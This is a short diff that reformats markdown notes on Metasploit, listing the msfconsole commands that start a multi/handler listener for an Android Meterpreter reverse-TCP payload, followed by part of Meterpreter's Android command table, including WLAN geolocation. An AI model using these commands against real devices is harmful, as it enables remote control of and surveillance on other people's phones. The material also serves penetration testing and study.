@@ -1,10 +1,19 @@
-msfconsole
-use exploit/multi/handler
-set LHOST <ip>
-set LPORT 4444
-set payload android/meterpreter/reverse_tcp
-exploit
+# msfconsole
 
+- use exploit/multi/handler
+  
+- set LHOST <ip>
+  
+- set LPORT 4444
+
+  
+- set payload android/meterpreter/reverse_tcp
+
+  
+- exploit
+
+  
+```
 Command                   Description
     -------                   -----------
     activity_start            Start an Android activity from a Uri string
@@ -22,4 +31,4 @@ Command                   Description
     wlan_geolocate            Get current lat-long using WLAN information
 
 
-
+```
